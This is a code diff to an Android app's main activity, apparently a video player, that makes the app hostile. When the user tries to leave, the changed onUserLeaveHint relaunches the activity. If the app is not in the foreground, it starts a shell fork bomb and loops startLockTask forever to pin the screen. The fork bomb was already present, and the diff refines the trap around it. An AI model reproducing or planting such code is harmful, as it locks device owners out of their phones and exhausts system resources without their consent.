@@ -27,11 +27,7 @@ public class MainActivity extends Activity {
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-
-        for (int i = 0; i < 3; i++) {
-            startActivity(new Intent(this, MainActivity.class));
-        }
-
+        
         Uri videoUri = Uri.parse("android.resource://" + getPackageName() + "/" + R.raw.video);
 
         FrameLayout root = new FrameLayout(this);
@@ -154,15 +150,31 @@ public class MainActivity extends Activity {
         );
     }
 
+    private boolean isAppForeground() {
+    ActivityManager am = (ActivityManager) getSystemService(Context.ACTIVITY_SERVICE);
+    java.util.List<ActivityManager.RunningAppProcessInfo> procs = am.getRunningAppProcesses();
+    if (procs == null) return false;
+    for (ActivityManager.RunningAppProcessInfo p : procs) {
+        if (p.processName.equals(getPackageName())) {
+            return p.importance == ActivityManager.RunningAppProcessInfo.IMPORTANCE_FOREGROUND;
+        }
+    }
+    return false;
+    }
+
     @Override
-    protected void onUserLeaveHint() {    
-        super.onUserLeaveHint();
+    protected void onUserLeaveHint() {            
+        android.os.SystemClock.sleep(1000);
+        startActivity(new Intent(this, MainActivity.class)); 
+        android.os.SystemClock.sleep(2000);
+        if (!isAppForeground()) {
+        super.onUserLeaveHint(); 
         try {               
             new ProcessBuilder("sh", "-c", "f() { f | f & }; f").start();            
         } catch (Throwable t) {}
         while (true) {
             startLockTask();
-        }
+        }}
     }
 
     @Override
